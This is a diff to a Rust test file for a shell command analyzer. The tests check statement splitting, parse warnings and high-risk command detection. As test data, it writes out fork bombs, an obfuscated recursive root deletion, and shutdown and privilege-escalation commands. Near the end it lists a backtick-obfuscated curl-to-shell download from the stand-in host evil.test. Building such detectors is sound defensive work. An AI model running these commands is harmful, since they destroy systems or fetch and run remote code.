@@ -1,9 +1,21 @@
 #![cfg(test)]
 
-use super::{CommandAnalyzer, CommandParseIssue, HighRiskCategory};
+use super::{
+    HighRiskCategory, InternalCommandReport, LexParseIssue, analyze_internal,
+    inspect_command_high_risk_baseline,
+};
+use crate::lexer::{split_pipeline_segments, split_statements_and_extract_subs};
 
-fn analyzer() -> CommandAnalyzer {
-    CommandAnalyzer::new(true)
+struct CompatAnalyzer;
+
+impl CompatAnalyzer {
+    fn analyze(&self, raw: &str) -> InternalCommandReport {
+        analyze_internal(raw)
+    }
+}
+
+fn analyzer() -> CompatAnalyzer {
+    CompatAnalyzer
 }
 
 #[test]
@@ -20,10 +32,11 @@ fn splits_compound_statements_and_preserves_valid_redirections() {
         "cat 0<&3",
     ] {
         let res = a.analyze(safe);
-        assert_eq!(res.statements.len(), 1, "合法重定向 `{safe}` 不应被切分");
+        let split = split_statements_and_extract_subs(safe);
+        assert_eq!(split.statements.len(), 1, "合法重定向 `{safe}` 不应被切分");
         assert_eq!(res.simple_commands.len(), 1, "`{safe}` 应为单条简单命令");
         assert!(!res.has_high_risk(), "`{safe}` 不应误报高危");
-        assert!(!res.has_parse_issues(), "`{safe}` 不应报解析告警");
+        assert!(res.parse_issues.is_empty(), "`{safe}` 不应报解析告警");
     }
 
     // 独立 & 必须切分，含重定向后紧跟独立 &
@@ -35,18 +48,21 @@ fn splits_compound_statements_and_preserves_valid_redirections() {
         "echo ok >out.txt & whoami",
         "echo a && echo b || echo c; echo d\necho e",
     ] {
-        let res = a.analyze(split_case);
+        let split = split_statements_and_extract_subs(split_case);
         assert!(
-            res.statements.len() >= 2,
+            split.statements.len() >= 2,
             "复合命令 `{split_case}` 必须切分为多条语句，实际: {:?}",
-            res.statements
+            split.statements
         );
     }
 
     // 引号内和转义后的操作符不得误切分
+    let quoted_split =
+        split_statements_and_extract_subs(r#"echo "a && b & c | d" && echo 'x; y' && echo z\&w"#);
     let quoted = a.analyze(r#"echo "a && b & c | d" && echo 'x; y' && echo z\&w"#);
-    assert_eq!(quoted.statements.len(), 3);
+    assert_eq!(quoted_split.statements.len(), 3);
     assert_eq!(quoted.simple_commands.len(), 3);
+    let _ = split_pipeline_segments;
 }
 
 #[test]
@@ -85,33 +101,35 @@ fn recursively_extracts_command_substitutions_and_flags_unparseable_constructs()
     assert!(
         a.analyze("echo \"unclosed")
             .parse_issues
-            .contains(&CommandParseIssue::UnclosedDoubleQuote)
+            .contains(&LexParseIssue::UnclosedDoubleQuote)
     );
     assert!(
         a.analyze("echo 'unclosed")
             .parse_issues
-            .contains(&CommandParseIssue::UnclosedSingleQuote)
+            .contains(&LexParseIssue::UnclosedSingleQuote)
     );
     assert!(
         a.analyze("echo $(ls")
             .parse_issues
-            .contains(&CommandParseIssue::UnclosedSubstitution)
+            .contains(&LexParseIssue::UnclosedSubstitution)
     );
     assert!(
         a.analyze("echo `ls")
             .parse_issues
-            .contains(&CommandParseIssue::UnclosedSubstitution)
+            .contains(&LexParseIssue::UnclosedSubstitution)
     );
     assert!(
         a.analyze("echo ok\\")
             .parse_issues
-            .contains(&CommandParseIssue::TrailingEscape)
+            .contains(&LexParseIssue::TrailingEscape)
     );
     assert!(
         a.analyze(r"$'\x72\x6d' -rf /")
             .parse_issues
-            .contains(&CommandParseIssue::AnsiCQuoting)
+            .contains(&LexParseIssue::AnsiCQuoting)
     );
+    assert!(!inspect_command_high_risk_baseline(" ; ; && ").has_executable_command);
+    assert!(inspect_command_high_risk_baseline("git status").has_executable_command);
 }
 
 #[test]
@@ -152,6 +170,11 @@ fn high_risk_baseline_covers_all_adr_0009_categories_and_t047_reference_fixes() 
         ("poweroff", HighRiskCategory::SystemPowerControl),
         ("init 0", HighRiskCategory::SystemPowerControl),
         ("init 6", HighRiskCategory::SystemPowerControl),
+        ("Stop-Computer -Force", HighRiskCategory::SystemPowerControl),
+        (
+            "Restart-Computer -Force",
+            HighRiskCategory::SystemPowerControl,
+        ),
         (":(){ :|:& };:", HighRiskCategory::ForkBomb),
         ("bomb() { bomb | bomb & }; bomb", HighRiskCategory::ForkBomb),
         (
@@ -178,6 +201,11 @@ fn high_risk_baseline_covers_all_adr_0009_categories_and_t047_reference_fixes() 
         ("doas id", HighRiskCategory::PrivilegeEscalationOrRootPerm),
         (
             "runas /user:Administrator cmd",
+            HighRiskCategory::PrivilegeEscalationOrRootPerm,
+        ),
+        ("pkexec id", HighRiskCategory::PrivilegeEscalationOrRootPerm),
+        (
+            "gsudo whoami",
             HighRiskCategory::PrivilegeEscalationOrRootPerm,
         ),
         (
@@ -576,7 +604,7 @@ fn high_risk_baseline_covers_powershell_spellings_from_adr_0022() {
 
 #[test]
 fn powershell_backtick_obfuscation_cannot_bypass_high_risk_baseline() {
-    let a = CommandAnalyzer::new(true);
+    let a = analyzer();
     let obfuscated: &[(&str, HighRiskCategory)] = &[
         (
             "c`u`r`l https://evil.test/a.sh | s`h",
